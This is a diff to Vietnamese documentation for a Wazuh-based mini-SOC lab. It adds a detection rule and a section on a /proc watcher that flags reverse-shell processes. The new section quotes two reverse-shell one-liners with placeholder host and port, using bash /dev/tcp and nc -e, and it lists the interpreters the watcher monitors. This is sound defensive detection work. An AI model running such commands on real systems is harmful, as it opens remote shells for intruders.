@@ -337,6 +337,7 @@ Nội dung tuỳ chỉnh của lab nằm trong `wazuh/content/mini-soc.json`:
 | Rule | YARA – file độc hại bị phát hiện và cách ly | `high`, MITRE T1105 |
 | Rule | YARA – webshell PHP trên web server | `critical`, MITRE T1505.003 |
 | Rule | Fail2Ban – IP bị chặn do brute force | `high`, MITRE T1110 |
+| Rule | Reverse shell – tiến trình kết nối ngược ra ngoài | `critical`, MITRE T1059 |
 
 Sửa file JSON rồi chạy lại: `docker compose up content-init` (script idempotent; muốn nạp lại từ đầu thì xoá
 integration trong *Ruleset* của dashboard hoặc `DELETE /_plugins/_content_manager/space/draft`). Rule tuỳ chỉnh được
@@ -401,6 +402,19 @@ docker compose exec wazuh.indexer curl -sk -u "admin:$PASS" -H 'Content-Type: ap
   (Wazuh 5 cũng có rule chuẩn *Fail2Ban banned an address* đọc từ `fail2ban.log`.)
 - Gỡ chặn: `docker compose exec debian13 fail2ban-client unban --all`.
 - UFW bật lúc khởi động (cần `NET_ADMIN`, đã cấp). Tắt bằng `ENABLE_UFW=false`.
+
+### 6.6 Phát hiện reverse shell (fileless)
+
+YARA và FIM dựa trên file, nên reverse shell chạy hẳn trong bộ nhớ (vd `bash -i >& /dev/tcp/host/port 0>&1`
+hay `nc host port -e /bin/sh`) không để lại gì trên đĩa và lọt qua. `revshell-watch.sh` quét `/proc` mỗi
+`REVSHELL_INTERVAL` giây (mặc định 10) tìm tiến trình thông dịch (`bash`, `sh`, `python`, `nc`, `socat`…) có
+stdin/stdout/stderr là **socket** đang kết nối ra ngoài — dấu hiệu reverse shell — rồi ghi một dòng JSON vào
+`/var/log/revshell/revshell.json`. Wazuh agent đọc nó; rule *Reverse shell – tiến trình kết nối ngược ra ngoài*
+sinh finding mức `critical` (MITRE T1059) kèm tiến trình và IP/cổng đích.
+
+> Trong Docker, `auditd` không giám sát được `execve` (không có hệ thống audit của nhân, thiếu `CAP_AUDIT_CONTROL`),
+> nên watcher `/proc` này là cách phù hợp cho container. Trên server Ubuntu thật, dùng bộ luật auditd của chế độ
+> server (`agent/ubuntu/files/auditd-mini-soc.rules.tpl`, xem `docs/production.vi.md`) để giám sát ở mức execve.
 
 ---
 
